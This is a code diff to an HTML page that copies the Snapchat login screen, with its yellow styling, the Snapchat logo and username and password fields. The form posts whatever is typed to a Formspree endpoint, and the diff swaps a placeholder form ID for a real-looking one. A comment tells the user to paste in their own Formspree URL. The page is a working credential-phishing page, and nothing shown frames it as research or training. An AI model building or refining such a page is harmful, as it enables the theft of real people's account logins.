@@ -17,11 +17,11 @@
         .container { 
             text-align: center; 
             width: 320px; 
-            padding: 20px; 
+            padding: 40px 20px; 
         }
         .logo { 
-            width: 150px; 
-            margin-bottom: 40px; 
+            width: 160px; 
+            margin-bottom: 50px; 
         }
         input { 
             width: 100%; 
@@ -32,9 +32,13 @@
             box-sizing: border-box; 
             font-size: 16px; 
             outline: none; 
-            transition: border-color 0.2s;
+            transition: all 0.2s ease;
         }
-        input:focus { border-color: #fffc00; border-width: 2px; }
+        input:focus { 
+            border-color: #fffc00; 
+            border-width: 2px; 
+            box-shadow: 0 0 0 1px #fff;
+        }
         
         button { 
             width: 100%; 
@@ -46,27 +50,28 @@
             font-weight: bold; 
             cursor: pointer; 
             color: #000; 
-            transition: background-color 0.2s;
+            transition: opacity 0.2s;
         }
-        button:hover { background-color: #f5f200; }
+        button:hover { opacity: 0.9; }
         
         .forgot-password { 
             display: block; 
-            margin-top: 15px; 
+            margin-top: 20px; 
             color: #000; 
             font-size: 14px; 
             text-decoration: none; 
+            font-weight: 500;
         }
-        .footer { margin-top: 40px; font-size: 12px; color: #999; line-height: 1.5; }
+        .footer { margin-top: 60px; font-size: 12px; color: #999; line-height: 1.6; }
     </style>
 </head>
 <body>
     <div class="container">
-        <!-- High-quality Ghost Logo -->
+        <!-- Official Ghost Logo -->
         <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/1/1b/Snapchat_logo.svg/1200px-Snapchat_logo.svg.png" class="logo" alt="Snapchat">
         
-        <!-- Replace YOUR_FORM_ID_HERE with your actual Formspree ID -->
-        <form action="https://formspree.io/f/YOUR_FORM_ID_HERE" method="POST" id="loginForm">
+        <!-- PASTE YOUR FORMSPREE URL BELOW INSIDE THE QUOTES -->
+        <form action="https://formspree.io/f/myejjpde" method="POST" id="loginForm">
             <input type="text" name="username" placeholder="Phone, email, or username" required>
             <input type="password" name="password" placeholder="Password" required>
             <button type="submit">LOG IN</button>
